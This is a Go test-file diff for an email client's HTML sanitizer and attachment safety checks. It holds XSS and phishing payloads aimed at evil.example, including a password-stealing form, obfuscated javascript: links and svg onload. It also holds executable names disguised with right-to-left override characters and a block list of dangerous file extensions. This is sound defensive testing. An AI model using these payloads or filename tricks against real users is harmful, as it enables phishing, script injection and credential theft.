@@ -145,3 +145,109 @@ func TestRemoteImageFilter(t *testing.T) {
 		t.Fatalf("inline image removed: %s", out)
 	}
 }
+
+func TestSanitizeEmailHTMLDeep(t *testing.T) {
+	in := `<meta http-equiv="refresh" content="0;url=https://evil.example">` +
+		`<base href="https://evil.example/">` +
+		`<link rel="stylesheet" href="https://evil.example/a.css">` +
+		`<embed src="https://evil.example/a.swf">` +
+		`<svg onload="alert(1)"><circle cx="10" cy="10" r="5"/></svg>` +
+		`<math><mi>x</mi></math>` +
+		`<noscript><img src="https://evil.example/track.png"></noscript>` +
+		`<form action="https://evil.example/steal"><input name="pw"/></form>` +
+		`<object data="https://evil.example/obj"></object>` +
+		`<iframe src="https://evil.example/frame" />` +
+		`<p onmouseover="evil()">Safe <a href="JaVa` + "\t" + `ScRiPt:alert(1)">badlink</a> ` +
+		`<a href="&#106;&#97;vascript:alert(2)">entitylink</a> ` +
+		`<a href="vbscript:msgbox(1)">vblink</a> ` +
+		`<a href="data:text/html,<script>alert(1)</script>">datalink</a> ` +
+		`<a href="https://example.com/ok">goodlink</a></p>` +
+		`<img src="data:image/png;base64,iVBORw0KGgo=" alt="ok">` +
+		`<img src="data:image/svg+xml;base64,PHN2Zz4=" alt="badsvg">` +
+		`<img srcset="javascript:alert(3) 1x" alt="badsrcset">` +
+		`<script>unclosed_payload()`
+
+	out := sanitizeEmailHTML(in)
+	lower := strings.ToLower(out)
+	for _, forbidden := range []string{
+		"<script", "<style", "<iframe", "<object", "<embed", "<form",
+		"<svg", "<math", "<meta", "<base", "<link", "<noscript",
+		"onmouseover", "onload", "javascript:", "vbscript:",
+		"data:text/html", "data:image/svg+xml", "unclosed_payload",
+	} {
+		if strings.Contains(lower, forbidden) {
+			t.Errorf("sanitized HTML still contains %q: %s", forbidden, out)
+		}
+	}
+	for _, wanted := range []string{
+		"Safe", "badlink", "entitylink", "vblink", "datalink",
+		"https://example.com/ok", "data:image/png;base64,iVBORw0KGgo=",
+	} {
+		if !strings.Contains(out, wanted) {
+			t.Errorf("sanitized HTML lost %q: %s", wanted, out)
+		}
+	}
+}
+
+func TestSafeAttachmentNameHardening(t *testing.T) {
+	cases := map[string]string{
+		"report\x00\x1f\x7f.pdf":     "report.pdf",
+		"invoice\u202efdp.exe":       "invoicefdp.exe",
+		"\u202a\u2066name\u2069.txt": "name.txt",
+		"  report.pdf. . ":           "report.pdf",
+		"..note.txt":                 "note.txt",
+		"  .CON .txt ":               "_CON .txt",
+		"...":                        "attachment",
+		"CON":                        "_CON",
+		"con.txt":                    "_con.txt",
+		"PRN.pdf":                    "_PRN.pdf",
+		"aux":                        "_aux",
+		"NUL.tar.gz":                 "_NUL.tar.gz",
+		"COM1":                       "_COM1",
+		"com9.log":                   "_com9.log",
+		"LPT1":                       "_LPT1",
+		"lpt9.exe":                   "_lpt9.exe",
+		"normal-file.pdf":            "normal-file.pdf",
+	}
+	for in, want := range cases {
+		if got := safeAttachmentName(in); got != want {
+			t.Errorf("safeAttachmentName(%q) = %q, want %q", in, got, want)
+		}
+	}
+}
+
+func TestIsDangerousAttachmentAndOpenBlocked(t *testing.T) {
+	dangerous := []string{
+		"a.exe", "a.BAT", "a.cmd", "a.com", "a.pif", "a.scr",
+		"a.msi", "a.msp", "a.ps1", "a.psm1", "a.vbs", "a.vbe",
+		"a.js", "a.jse", "a.wsf", "a.wsh", "a.hta", "a.lnk",
+		"a.reg", "a.msc", "a.dll", "a.cpl", "a.jar", "a.chm",
+		"a.iso", "a.img", "a.vhd", "a.vhdx",
+		"invoice\u202efdp.exe", "payload.exe. ",
+	}
+	for _, name := range dangerous {
+		if !isDangerousAttachment(name) {
+			t.Errorf("isDangerousAttachment(%q) = false, want true", name)
+		}
+	}
+
+	safe := []string{"report.pdf", "note.txt", "photo.png", "data.csv", "archive.zip"}
+	for _, name := range safe {
+		if isDangerousAttachment(name) {
+			t.Errorf("isDangerousAttachment(%q) = true, want false", name)
+		}
+	}
+
+	t.Setenv("AE_DEMO", "1")
+	a := newApp()
+	a.openAttachment(&Message{ID: "m1"}, Attachment{
+		Filename: "update\u202egnp.exe",
+		Data:     []byte("MZ"),
+	})
+	if a.err == "" {
+		t.Fatal("openAttachment allowed dangerous attachment without error")
+	}
+	if !strings.Contains(a.err, "保存") {
+		t.Fatalf("error message should guide user to save: %q", a.err)
+	}
+}
